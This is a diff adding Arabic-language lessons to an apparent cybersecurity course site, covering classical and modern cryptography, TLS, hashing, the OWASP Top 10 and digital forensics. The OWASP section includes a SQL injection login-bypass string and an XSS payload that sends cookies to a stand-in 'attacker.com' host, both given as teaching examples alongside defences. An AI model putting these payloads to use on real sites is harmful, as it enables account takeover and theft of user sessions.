+            <span class="t-comment"># Original alphabet:</span><br>
+            <span class="t-output">A B C D E F G H I J K ...</span><br>
+            <span class="t-comment"># After shift +3:</span><br>
+            <span class="t-output">D E F G H I J K L M N ...</span><br>
+            <br>
+            <span class="t-comment"># Encrypt HELLO with shift 3:</span><br>
+            <span class="t-cmd">H→K  E→H  L→O  L→O  O→R</span><br>
+            <span class="t-output">Ciphertext: KHOOR</span><br>
+            <br>
+            <span class="t-comment"># Decrypt: shift back by 3</span><br>
+            <span class="t-cmd">K→H  H→E  O→L  O→L  R→O  →  HELLO ✓</span>
+          </div>
+        </div>
+        <p><strong>نقطة ضعفه:</strong> لا يوجد إلا 25 إزاحة ممكنة — أي شخص يجرّبها واحدة واحدة يكسر الشفرة في دقائق.</p>
+        <div class="terminal-block" style="margin-top:0.8rem">
+          <div class="terminal-header"><span>Caesar Cipher — Math Formula</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># Encrypt:  C = (P + K) mod 26</span><br>
+            <span class="t-comment"># Decrypt:  P = (C - K) mod 26</span><br>
+            <br>
+            <span class="t-comment"># Each letter has a value: a=0, b=1, c=2, ... z=25</span><br>
+            <span class="t-comment"># mod 26: if sum exceeds 25, wrap back to start</span><br>
+            <span class="t-cmd">Example:  z(25) + K(3) = 28 → 28 mod 26 = 2 → c ✓</span>
+          </div>
+        </div>
+
+        <h4 style="margin:1.5rem 0 0.5rem;color:var(--primary)">🗂️ جدول الاستبدال العشوائي — Monoalphabetic Substitution</h4>
+        <p>لا توجد معادلة — بل جدول استبدال عشوائي كامل يربط كل حرف بحرف آخر مختلف ثابت. عدد المفاتيح الممكنة = <strong>26!</strong> ≈ 4×10²⁶ — يجعل هجوم القوة العمياء مستحيلاً عملياً.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Monoalphabetic Substitution Table</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># Plain:   A B C D E F G H I J K L M N O P Q R S T U V W X Y Z</span><br>
+            <span class="t-comment"># Cipher:  Q W E R T Y U I O P A S D F G H J K L Z X C V B N M</span><br>
+            <br>
+            <span class="t-cmd">HELLO → ITSSG</span>
+          </div>
+        </div>
+        <div style="background:var(--card-bg);border-right:4px solid var(--primary);border-radius:8px;padding:1rem 1.2rem;margin-top:0.8rem">
+          <strong style="color:var(--primary)">⚠️ نقطة ضعف هذا النوع</strong>
+          <p style="margin-top:0.5rem">رغم ضخامة عدد المفاتيح (26!)، يُكسر بسهولة بأسلوب <strong>تحليل التكرار (Frequency Analysis)</strong>:</p>
+          <ul style="margin-right:1.2rem;line-height:1.9;margin-top:0.3rem">
+            <li>في الإنجليزية الحرف <strong>E</strong> هو الأكثر تكراراً (≈12.7%)، تليه T ثم A ثم O...</li>
+            <li>المهاجم يحلل تكرار الحروف في النص المشفر ويُطابقها مع الترتيب المعروف</li>
+            <li>بهذا يستنتج جدول الاستبدال دون الحاجة لتجربة أي مفتاح</li>
+          </ul>
+          <p style="margin-top:0.5rem">هذه التقنية اكتشفها العالم العربي <strong>الكِندي</strong> في القرن التاسع الميلادي في كتابه "رسالة في استخراج المعمّى".</p>
+        </div>
+
+        <div class="info-box" style="margin:1rem 0">
+          <strong>📊 Monoalphabetic vs Polyalphabetic — لماذا اخترع الناس فيجنير؟</strong>
+          <p style="margin-top:0.5rem">المشفرات وحيدة الحرف (قيصر، الضرب، جدول الاستبدال): نفس الحرف يُعطي <em>دائماً</em> نفس النتيجة → تحليل التكرار يكشفها.<br>
+          المشفرات متعددة الحروف (فيجنير): نفس الحرف يُعطي <em>نتائج مختلفة</em> حسب موضعه → تحليل التكرار لا يجدي.</p>
+        </div>
+
+        <h4 style="margin:1.5rem 0 0.5rem;color:var(--primary)">🔑 شفرة فيجنير (Vigenère Cipher)</h4>
+        <p>ظهرت في القرن الـ16 لتحلّ ضعف قيصر. بدلاً من إزاحة ثابتة، تستخدم <strong>كلمة مفتاح</strong> — كل حرف من المفتاح يحدد إزاحة مختلفة.</p>
+        <p style="margin-bottom:0.5rem">أولاً، كل حرف في الأبجدية له قيمة عددية:</p>
+        <table class="content-table" style="font-family:monospace;font-size:0.88rem;text-align:center">
+          <thead><tr><th>A</th><th>B</th><th>C</th><th>D</th><th>E</th><th>F</th><th>G</th><th>H</th><th>I</th><th>J</th><th>K</th><th>L</th><th>M</th></tr></thead>
+          <tbody><tr><td>0</td><td>1</td><td>2</td><td>3</td><td>4</td><td>5</td><td>6</td><td>7</td><td>8</td><td>9</td><td>10</td><td>11</td><td>12</td></tr></tbody>
+          <thead><tr><th>N</th><th>O</th><th>P</th><th>Q</th><th>R</th><th>S</th><th>T</th><th>U</th><th>V</th><th>W</th><th>X</th><th>Y</th><th>Z</th></tr></thead>
+          <tbody><tr><td>13</td><td>14</td><td>15</td><td>16</td><td>17</td><td>18</td><td>19</td><td>20</td><td>21</td><td>22</td><td>23</td><td>24</td><td>25</td></tr></tbody>
+        </table>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Vigenere — Key: KEY, Plaintext: ATTACK</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># Plaintext:  A  T  T  A  C  K</span><br>
+            <span class="t-comment"># Key repeat: K  E  Y  K  E  Y</span><br>
+            <span class="t-comment"># Key values: K=10, E=4, Y=24</span><br>
+            <br>
+            <span class="t-cmd">A(0)  + K(10) = 10       → K</span><br>
+            <span class="t-cmd">T(19) + E(4)  = 23       → X</span><br>
+            <span class="t-cmd">T(19) + Y(24) = 43 mod 26 = 17 → R</span><br>
+            <span class="t-cmd">A(0)  + K(10) = 10       → K</span><br>
+            <span class="t-cmd">C(2)  + E(4)  = 6        → G</span><br>
+            <span class="t-cmd">K(10) + Y(24) = 34 mod 26 = 8  → I</span><br>
+            <br>
+            <span class="t-output">ATTACK → KXRKGI</span>
+          </div>
+        </div>
+        <p>ظلّت فيجنير آمنة لقرون، حتى اكتشف عالم الرياضيات Charles Babbage طريقة لكسرها عام 1854 بتحليل تكرار الأنماط.</p>
+
+      </div>
+
+      <!-- التشفير بالمناقلة -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#a29bfe20;color:#a29bfe">↔️</span> التشفير بالمناقلة — Transposition Ciphers</h3>
+        <p>مشفرات الاستبدال تُغيّر <strong>الحروف نفسها</strong>. مشفرات المناقلة تُغيّر <strong>مواضعها فقط</strong> — الحروف تبقى كما هي لكن ترتيبها يتبدّل كلياً.</p>
+        <table class="content-table">
+          <thead><tr><th></th><th>مشفرات الاستبدال</th><th>مشفرات المناقلة</th></tr></thead>
+          <tbody>
+            <tr><td><strong>ما الذي يتغير؟</strong></td><td>الحروف نفسها</td><td>مواضع الحروف فقط</td></tr>
+            <tr><td><strong>مثال</strong></td><td>HELLO → KHOOR (حروف مختلفة)</td><td>HELLO → EHLOL (نفس الحروف، ترتيب مختلف)</td></tr>
+          </tbody>
+        </table>
+
+        <h4 style="margin:1.2rem 0 0.5rem;color:var(--primary)">1️⃣ عديم المفتاح — Keyless Transposition</h4>
+        <p>أبسط الأنواع. لا يوجد مفتاح سري — الطرفان يتفقان مسبقاً على طريقة الكتابة والقراءة فقط.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>meetmeatthepark — 4 columns</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># Step 1: write into the table row by row</span><br>
+            <span class="t-cmd">Col:   1  2  3  4</span><br>
+            <span class="t-cmd">       m  e  e  t</span><br>
+            <span class="t-cmd">       m  e  a  t</span><br>
+            <span class="t-cmd">       t  h  e  p</span><br>
+            <span class="t-cmd">       a  r  k  _</span><br>
+            <br>
+            <span class="t-comment"># Step 2: read column by column</span><br>
+            <span class="t-cmd">Col1: mmta | Col2: eehr | Col3: eaek | Col4: ttp</span><br>
+            <span class="t-output">Ciphertext: MMTAEEHREAEKTTP</span><br>
+            <br>
+            <span class="t-comment"># Decrypt: write ciphertext column by column → read row by row</span>
+          </div>
+        </div>
+
+        <h4 style="margin:1.5rem 0 0.5rem;color:var(--primary)">2️⃣ مزود بمفتاح — Keyed Transposition</h4>
+        <p>يُضاف مفتاح يحدد ترتيب الحروف داخل كل كتلة. النص يُقسَّم لكتل بحجم محدد ويُطبَّق المفتاح على كل كتلة بشكل مستقل.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Key: 3 1 4 5 2 — Block: ENEMY</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># Key meaning: char at pos 1 → moves to pos 3</span><br>
+            <span class="t-comment">#              char at pos 2 → moves to pos 5</span><br>
+            <span class="t-comment">#              char at pos 3 → moves to pos 1 ... etc</span><br>
+            <br>
+            <span class="t-comment"># Original positions:  1  2  3  4  5</span><br>
+            <span class="t-cmd">                      E  N  E  M  Y</span><br>
+            <span class="t-comment"># New positions:       3  5  1  2  4</span><br>
+            <span class="t-output">Result:               E  M  E  Y  N  →  EEMYN</span><br>
+            <br>
+            <span class="t-comment"># Padding: add X or Z to complete the last block if needed</span><br>
+            <span class="t-comment"># Decrypt: reverse the key exactly</span>
+          </div>
+        </div>
+
+        <h4 style="margin:1.5rem 0 0.5rem;color:var(--primary)">3️⃣ الدمج بين الاستبدال والمناقلة</h4>
+        <p>طرق التشفير الحديثة تدمج الأسلوبين معاً. مثلاً <strong>AES</strong> يطبّق في كل جولة تحويلات استبدال (<em>SubBytes</em>) ثم تحويلات مناقلة (<em>ShiftRows</em>) — هذا الدمج هو سبب أمانه الاستثنائي.</p>
+        <table class="content-table">
+          <thead><tr><th>النوع</th><th>يحتاج مفتاحاً؟</th><th>الأمان</th><th>الاستخدام</th></tr></thead>
+          <tbody>
+            <tr><td>عديم المفتاح</td><td>لا</td><td>ضعيف</td><td>تعليمي / تاريخي</td></tr>
+            <tr><td>مزود بمفتاح</td><td>نعم</td><td>متوسط</td><td>تاريخي (حروب)</td></tr>
+            <tr><td>الدمج (استبدال + مناقلة)</td><td>نعم</td><td>قوي جداً</td><td>أساس AES الحديث</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <!-- ③ أنواع التشفير الحديث -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">🔑</span> أنواع التشفير الحديث</h3>
+        <table class="content-table">
+          <thead>
+            <tr><th>النوع</th><th>كيف يعمل</th><th>الاستخدام</th><th>مثال</th></tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><strong>تشفير متماثل</strong><br><small>Symmetric</small></td>
+              <td>مفتاح واحد للتشفير وفك التشفير</td>
+              <td>تشفير الملفات والأقراص</td>
+              <td>AES-256</td>
+            </tr>
+            <tr>
+              <td><strong>تشفير غير متماثل</strong><br><small>Asymmetric</small></td>
+              <td>مفتاح عام للتشفير + مفتاح خاص لفك التشفير</td>
+              <td>HTTPS، البريد الإلكتروني الآمن</td>
+              <td>RSA، ECC</td>
+            </tr>
+            <tr>
+              <td><strong>دوال التجزئة</strong><br><small>Hash Functions</small></td>
+              <td>تحويل أحادي الاتجاه — لا يمكن العكس</td>
+              <td>تخزين كلمات المرور</td>
+              <td>SHA-256، bcrypt، Argon2</td>
+            </tr>
+          </tbody>
+        </table>
+
+        <div class="info-box" style="margin-top:1rem">
+          <strong>🖼️ وأيضاً: إخفاء المعلومات — Steganography</strong>
+          <p style="margin-top:0.5rem">التشفير يجعل البيانات <em>غير مقروءة</em> لكنها مرئية. أما <strong>Steganography</strong> فيخفي وجود البيانات كلياً داخل ملف عادي — صورة، أغنية، أو فيديو.</p>
+          <p><strong>الفرق باختصار:</strong> التشفير يقول "لديّ رسالة لكنها مشفّرة". Steganography يقول "لا توجد رسالة أصلاً".</p>
+          <p><strong>مثال:</strong> إخفاء نص "موعدنا غداً الساعة 8" داخل صورة قطة — تبدو الصورة عادية تماماً، ومن يعرف الأداة والمفتاح فقط يستخرج النص. يستخدمه المهاجمون أحياناً لإخفاء أوامر خبيثة داخل صور لتجاوز برامج الحماية. من أشهر الأدوات: Steghide وOpenStego.</p>
+        </div>
+      </div>
+
+      <!-- ④ AES-256 -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#00b89420;color:#00b894">⚙️</span> AES-256 — المعيار الذهبي للتشفير المتماثل</h3>
+        <p><strong>AES (Advanced Encryption Standard)</strong> هو الخوارزمية التي يثق بها الجيش الأمريكي لتشفير وثائقه السرية، ونفس الخوارزمية التي تحمي ملفاتك اليومية.</p>
+        <div class="flow-diagram">
+          <span class="flow-step">النص الأصلي "مرحبا"</span>
+          <span class="flow-arrow">←</span>
+          <span class="flow-step">AES + مفتاح 256 بت</span>
+          <span class="flow-arrow">←</span>
+          <span class="flow-step">نص مشفر: 3f8a9b...</span>
+          <span class="flow-arrow">←</span>
+          <span class="flow-step">AES + نفس المفتاح</span>
+          <span class="flow-arrow">←</span>
+          <span class="flow-step">"مرحبا" مرة أخرى</span>
+        </div>
+        <p>الرقم <strong>256</strong> يعني طول المفتاح: 256 بت = 2²⁵⁶ احتمال ممكن. لكسر هذا التشفير بالقوة العمياء، ستحتاج أقوى حاسوب في العالم أكثر من عمر الكون.</p>
+      </div>
+
+      <!-- ⑤ HTTPS/TLS -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">🌐</span> HTTPS وبصمة القفل — كيف يُشفَّر تصفحك؟</h3>
+        <p>عندما ترى 🔒 في شريط العنوان، اتصالك محمي بـ <strong>TLS (Transport Layer Security)</strong>. إليك ما يحدث في أجزاء من الثانية:</p>
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-text"><strong>Client Hello:</strong> متصفحك يرسل قائمة بخوارزميات التشفير التي يدعمها.</div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-text"><strong>Server Hello + شهادة SSL:</strong> الموقع يختار الخوارزمية ويرسل شهادته الرقمية (موقّعة من جهة موثوقة مثل DigiCert أو Let's Encrypt).</div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-text"><strong>Key Exchange:</strong> يتبادلان مفتاحاً سرياً مؤقتاً بطريقة آمنة (Diffie-Hellman) دون أن ينقلاه عبر الشبكة.</div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-text"><strong>Encrypted Session:</strong> كل البيانات مشفّرة بـ AES باستخدام المفتاح المتبادل — حتى لو التقط أحدهم الحزم لا يرى شيئاً.</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- ⑥ E2EE -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#74b9ff20;color:#0984e3">📱</span> التشفير من طرف إلى طرف (E2EE) — حتى الشركة لا ترى رسائلك</h3>
+        <p><strong>End-to-End Encryption</strong> يعني أن رسالتك تُشفَّر على هاتفك وتُفكّ شفرتها فقط على هاتف المستلم. الشركة نفسها لا تملك مفتاح فك التشفير.</p>
+        <table class="content-table">
+          <thead><tr><th>التطبيق</th><th>E2EE افتراضي؟</th><th>الخوارزمية</th><th>ملاحظة</th></tr></thead>
+          <tbody>
+            <tr><td>Signal</td><td>✅ دائماً</td><td>Signal Protocol</td><td>المعيار الذهبي</td></tr>
+            <tr><td>WhatsApp</td><td>✅ دائماً</td><td>Signal Protocol</td><td>لكن Metadata تُجمع</td></tr>
+            <tr><td>iMessage</td><td>✅ بين Apple</td><td>RSA + AES</td><td>SMS العادي غير مشفر</td></tr>
+            <tr><td>Telegram</td><td>⚠️ اختياري فقط</td><td>MTProto</td><td>المحادثات العادية غير E2EE</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <!-- ⑦ Hash Functions -->
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#a29bfe20;color:#a29bfe">🔢</span> دوال التجزئة — البصمة التي لا تُعاد</h3>
+        <p>دالة التجزئة تحوّل أي نص إلى بصمة ثابتة الطول. لا يمكن العكس أبداً — ولهذا تُخزَّن كلمات المرور هكذا لا كنص عادي.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Terminal</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># تغيير حرف واحد يغيّر كل شيء (Avalanche Effect)</span><br>
+            <span class="t-cmd">SHA256("مرحبا")</span> → <span class="t-output">a3f8c2d9e1b7...</span><br>
+            <span class="t-cmd">SHA256("مرحبً")</span> → <span class="t-output">7f2e9a1c4b6d...</span><br>
+            <br>
+            <span class="t-comment"># كلمة المرور تُخزَّن كـ Hash + Salt (قيمة عشوائية)</span><br>
+            <span class="t-cmd">bcrypt("MyPassword123") → $2b$12$abc...xyz</span><br>
+            <span class="t-comment"># الـ Salt يمنع هجمات Rainbow Table</span>
+          </div>
+        </div>
+        <p>موقع <strong>haveibeenpwned.com</strong> يتحقق إن كانت بصمة كلمة مرورك ظهرت في تسريبات — دون أن يعرف كلمة المرور نفسها.</p>
+      </div>
+
+      <!-- ⑧ Story -->
+      <div class="content-block story-block">
+        <h3>📖 قصة حقيقية — سرقة أسرار WhatsApp بدون كسر التشفير</h3>
+        <p>في 2019، استُخدم برنامج التجسس <strong>Pegasus</strong> لاختراق هاتف جيف بيزوس (مؤسس Amazon). WhatsApp كان مشفراً بالكامل — لكن المهاجم لم يكسر التشفير أبداً. بدلاً من ذلك، استغلّ <strong>ثغرة في تطبيق WhatsApp نفسه</strong> لتثبيت برنامج تجسس يقرأ الرسائل بعد فك تشفيرها مباشرةً على الجهاز.</p>
+        <p><strong>الدرس:</strong> التشفير يحمي البيانات أثناء النقل، لكن لا شيء يحميك إذا اخترق أحدهم جهازك نفسه. أمان الجهاز لا يقل أهمية عن قوة التشفير.</p>
+      </div>
+
+      <!-- ⑨ Key Points -->
+      <div class="content-block keypoints-block">
+        <h3>✅ النقاط الأساسية</h3>
+        <ul>
+          <li>الخوارزميات الكلاسيكية (قيصر، فيجنير) كُسِرت لاعتمادها على أنماط — التشفير الحديث يحلّ هذا بالرياضيات</li>
+          <li>AES-256: التشفير المتماثل — مفتاح واحد، سريع، يستخدمه الجيش والبنوك</li>
+          <li>RSA/ECC: التشفير غير المتماثل — مفتاحان، يُشكّل أساس HTTPS</li>
+          <li>E2EE: حتى الشركة لا تستطيع قراءة رسائلك</li>
+          <li>Hash + Salt: الطريقة الصحيحة الوحيدة لتخزين كلمات المرور</li>
+          <li>Steganography يُخفي وجود الرسالة — التشفير يُخفي محتواها</li>
+        </ul>
+      </div>
+
+      <!-- ⑩ Did You Know -->
+      <div class="content-block didyouknow-block">
+        <h3>💡 هل تعلم؟</h3>
+        <p>الحاسبات الكمومية (Quantum Computers) تهدد خوارزميات مثل RSA لأنها تستطيع كسرها بسرعة مذهلة. لذا يعمل العلماء الآن على <strong>Post-Quantum Cryptography</strong> — خوارزميات تشفير جديدة مقاومة للكم. في 2024، أعلن NIST أول مجموعة من هذه المعايير الجديدة، وعلى الأرجح ستحلّ محلّ RSA وECC في السنوات القادمة.</p>
+      </div>
+    </div>
+
+    <!-- ══════════ TOPIC 16 ══════════ -->
+    <div id="topic16" class="section">
+      <div class="section-header">
+        <h2 class="section-title">🌐 OWASP العشرة الأوائل — أخطر ثغرات الويب</h2>
+      </div>
+
+      <div class="content-block intro-block">
+        <p><strong>OWASP (Open Worldwide Application Security Project)</strong> منظمة غير ربحية تجمع خبراء الأمن السيبراني حول العالم. كل بضع سنوات، يصدرون قائمة بأخطر 10 ثغرات أمنية في تطبيقات الويب بناءً على بيانات حقيقية من آلاف المواقع المخترقة.</p>
+        <p>هذه القائمة أصبحت المرجع العالمي للمطوّرين والمختبرين الأمنيين. فهمها يعني فهم كيف يفكر المهاجم عند استهداف موقع ويب.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#e1705520;color:#e17055">⚠️</span> OWASP Top 10 — 2021</h3>
+        <table class="content-table">
+          <thead><tr><th>الرتبة</th><th>الثغرة</th><th>مثال بسيط</th></tr></thead>
+          <tbody>
+            <tr><td>A01</td><td><strong>Broken Access Control</strong> — كسر التحكم بالصلاحيات</td><td>مستخدم عادي يصل لصفحة المدير</td></tr>
+            <tr><td>A02</td><td><strong>Cryptographic Failures</strong> — إخفاق التشفير</td><td>موقع يخزن كلمات المرور بدون تشفير</td></tr>
+            <tr><td>A03</td><td><strong>Injection</strong> — حقن الكود</td><td>SQL Injection, XSS</td></tr>
+            <tr><td>A04</td><td><strong>Insecure Design</strong> — تصميم غير آمن</td><td>عدم التحقق من هوية المستخدم أصلاً</td></tr>
+            <tr><td>A05</td><td><strong>Security Misconfiguration</strong> — إعداد خاطئ</td><td>ترك كلمة مرور admin/admin الافتراضية</td></tr>
+            <tr><td>A06</td><td><strong>Vulnerable Components</strong> — مكونات قديمة</td><td>استخدام مكتبة بثغرة معروفة</td></tr>
+            <tr><td>A07</td><td><strong>Auth Failures</strong> — إخفاق المصادقة</td><td>السماح بتخمين كلمة المرور بلا حد</td></tr>
+            <tr><td>A08</td><td><strong>Data Integrity Failures</strong> — فشل سلامة البيانات</td><td>تحديث تلقائي من مصدر غير موثوق</td></tr>
+            <tr><td>A09</td><td><strong>Logging Failures</strong> — إخفاق التسجيل</td><td>لا سجلات تكشف الاختراق</td></tr>
+            <tr><td>A10</td><td><strong>SSRF</strong> — تزوير الطلبات من الخادم</td><td>جعل الخادم يطلب بيانات داخلية سرية</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">💉</span> A03 — Injection: SQL Injection بالتفصيل</h3>
+        <p><strong>SQL Injection</strong> هي الثغرة الأشهر في تاريخ الويب. تحدث عندما يُدرج المهاجم كوداً داخل حقول الإدخال ليتلاعب بقاعدة البيانات.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>مثال — نموذج دخول ضعيف</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># الاستعلام الطبيعي في قاعدة البيانات:</span><br>
+            <span class="t-cmd">SELECT * FROM users WHERE username='ahmed' AND password='1234'</span><br>
+            <br>
+            <span class="t-comment"># المهاجم يكتب في حقل اسم المستخدم: admin'--</span><br>
+            <span class="t-cmd">SELECT * FROM users WHERE username='admin'--' AND password='أي شيء'</span><br>
+            <span class="t-output">← الـ -- تُعلّق باقي الاستعلام فيدخل بدون كلمة مرور!</span>
+          </div>
+        </div>
+        <p><strong>الحل:</strong> استخدام <em>Prepared Statements</em> — تُفصل البيانات عن الكود ولا يمكن للمهاجم حقن أوامر.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#fdcb6e20;color:#e17055">🖥️</span> XSS — حقن الكود في المتصفح</h3>
+        <p><strong>Cross-Site Scripting (XSS)</strong> يسمح للمهاجم بحقن كود JavaScript في صفحة يراها المستخدمون الآخرون. عندما تفتح الصفحة، ينفّذ الكود على جهازك.</p>
+        <div class="info-box">
+          <strong>⚡ مثال:</strong> في موقع منتدى ضعيف، يكتب المهاجم في التعليقات:<br>
+          <code style="background:rgba(0,0,0,0.2);padding:4px 8px;border-radius:4px;font-family:monospace">&lt;script&gt;document.location='attacker.com?c='+document.cookie&lt;/script&gt;</code><br>
+          كل من يقرأ التعليق، يُرسل كوكيز جلسته للمهاجم الذي يستولي على حسابه.
+        </div>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#a29bfe20;color:#a29bfe">🚪</span> A01 — IDOR: دخول غير مصرح به</h3>
+        <p><strong>Insecure Direct Object Reference (IDOR)</strong> يحدث عندما يمكن تعديل رقم في الرابط للوصول لبيانات شخص آخر.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>مثال IDOR</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># ملفك الشخصي:</span><br>
+            <span class="t-cmd">https://example.com/profile?id=1234</span><br>
+            <br>
+            <span class="t-comment"># المهاجم يغيّر الرقم:</span><br>
+            <span class="t-cmd">https://example.com/profile?id=1235</span><br>
+            <span class="t-output">← يرى بيانات شخص آخر إذا لم يتحقق الموقع من الصلاحيات!</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="content-block story-block">
+        <h3>📖 قصة حقيقية — اختراق Yahoo بـ SQL Injection</h3>
+        <p>في 2012، اخترق مجموعة من الهاكرز قاعدة بيانات Yahoo! Voices باستخدام SQL Injection بسيط، وسرقوا بيانات <strong>450,000 مستخدم</strong> بما فيها كلمات المرور المحفوظة كنص عادي غير مشفّر (ثغرة A02 و A03 معاً).</p>
+        <p>لاحقاً اتضح أن Yahoo عانت من اختراقات أكبر بكثير — في 2016 أُعلن أن 3 مليار حساب تأثرت في اختراق 2013. كان هذا أكبر اختراق في التاريخ.</p>
+      </div>
+
+      <div class="content-block keypoints-block">
+        <h3>✅ النقاط الأساسية</h3>
+        <ul>
+          <li>OWASP Top 10 هو دليل أخطر الثغرات للمطوّرين والمختبرين الأمنيين</li>
+          <li>SQL Injection تُدمر قواعد البيانات — تحمّيها بـ Prepared Statements</li>
+          <li>XSS تسرق جلسات المستخدمين — تحمّيها بـ Content Security Policy و Sanitization</li>
+          <li>IDOR ثغرة شائعة جداً — يجب التحقق من صلاحيات كل طلب</li>
+          <li>Broken Access Control هو الأخطر (A01) — أكثر من 94% من التطبيقات اختُبرت به</li>
+        </ul>
+      </div>
+
+      <div class="content-block didyouknow-block">
+        <h3>💡 هل تعلم؟</h3>
+        <p>هناك مسابقات تُسمى <strong>Bug Bounty Programs</strong> تدفع فيها شركات مثل Google وFacebook والحكومة الأمريكية مكافآت مالية لمن يجد ثغرات في مواقعها ويُبلّغ عنها بشكل مسؤول. بعض الباحثين يكسبون مئات الآلاف من الدولارات سنوياً من اكتشاف ثغرات OWASP!</p>
+      </div>
+    </div>
+
+    <!-- ══════════ TOPIC 17 ══════════ -->
+    <div id="topic17" class="section">
+      <div class="section-header">
+        <h2 class="section-title">🔍 الطب الشرعي الرقمي — المحقق في عالم البيانات</h2>
+      </div>
+
+      <div class="content-block intro-block">
+        <p>هل شاهدت يوماً في مسلسل جرائم كيف يجمع المحققون الأدلة من مسرح الجريمة؟ الطب الشرعي الرقمي يفعل نفس الشيء لكن في العالم الرقمي. عندما تحدث جريمة إلكترونية — اختراق، سرقة بيانات، ابتزاز — يأتي خبراء الطب الشرعي الرقمي ليجمعوا الأدلة ويتتبعوا الجاني.</p>
+        <p><strong>Digital Forensics</strong> هو علم استخراج وتحليل وتوثيق الأدلة الرقمية من الأجهزة الإلكترونية بطريقة قانونية مقبولة أمام المحاكم.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#74b9ff20;color:#0984e3">🏛️</span> المبادئ الأربعة للطب الشرعي الرقمي</h3>
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-text"><strong>الحفاظ على الأدلة:</strong> لا تلمس الأجهزة الأصلية. أول خطوة هي إيقاف أي تغيير في البيانات وإنشاء نسخة طبق الأصل.</div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-text"><strong>سلسلة الحضانة (Chain of Custody):</strong> كل شخص يلمس الدليل يُسجَّل. إذا انكسرت السلسلة، قد يُرفض الدليل في المحكمة.</div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-text"><strong>التوثيق الكامل:</strong> كل إجراء يُسجَّل بالتاريخ والوقت والشخص المسؤول. الشفافية مطلقة.</div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-text"><strong>قابلية التكرار:</strong> أي محقق آخر يجب أن يصل لنفس النتائج باتباع نفس الخطوات.</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#6c5ce720;color:#6c5ce7">💾</span> الصورة الجنائية (Forensic Image) — نسخة مثالية</h3>
+        <p>أول ما يفعله المحقق الرقمي هو إنشاء <strong>Forensic Image</strong>: نسخة بت-بت (Bit-by-Bit) طبق الأصل من الجهاز — تشمل الملفات المحذوفة والأماكن الفارغة وكل شيء.</p>
+        <div class="terminal-block">
+          <div class="terminal-header"><span>Terminal — إنشاء صورة جنائية</span></div>
+          <div class="terminal-body">
+            <span class="t-comment"># أداة dd لإنشاء نسخة طبق الأصل</span><br>
+            <span class="t-cmd">dd if=/dev/sda of=evidence.img bs=4096 conv=noerror,sync</span><br>
+            <span class="t-output">Reading /dev/sda (500GB)... done</span><br>
+            <br>
+            <span class="t-comment"># التحقق من سلامة النسخة بالـ Hash</span><br>
+            <span class="t-cmd">sha256sum evidence.img</span><br>
+            <span class="t-output">a3f8c2d9... evidence.img</span><br>
+            <span class="t-comment"># إذا تغيّر الـ Hash = تغيّرت البيانات = دليل فاسد</span>
+          </div>
+        </div>
+        <p>يُستخدم <strong>Faraday Bag</strong> (كيس معزول إلكترونياً) لعزل الهاتف عن الشبكات حتى لا يمكن مسحه عن بُعد قبل التحليل.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#fdcb6e20;color:#e17055">🧠</span> تحليل الذاكرة الحية (RAM Forensics)</h3>
+        <p>الـ RAM <strong>متطايرة (Volatile)</strong> — تُمسح فور إيقاف الجهاز. لذا يجب التقاط محتواها قبل إيقاف التشغيل. تحتوي الذاكرة على:</p>
+        <ul style="margin-right:1.5rem;line-height:2">
+          <li>كلمات مرور مفتوحة في الجلسة الحالية</li>
+          <li>مفاتيح التشفير النشطة (يمكن فك تشفير القرص بها)</li>
+          <li>العمليات والبرامج التي تعمل في الخلفية</li>
+          <li>الشبكات المتصلة والاتصالات الجارية</li>
+        </ul>
+        <p>أداة <strong>Volatility</strong> (مجانية ومفتوحة المصدر) هي الأداة القياسية لتحليل صور الـ RAM.</p>
+      </div>
+
+      <div class="content-block">
+        <h3><span class="block-icon" style="background:#a29bfe20;color:#a29bfe">🛠️</span> أدوات الطب الشرعي الرقمي</h3>
+        <table class="content-table">
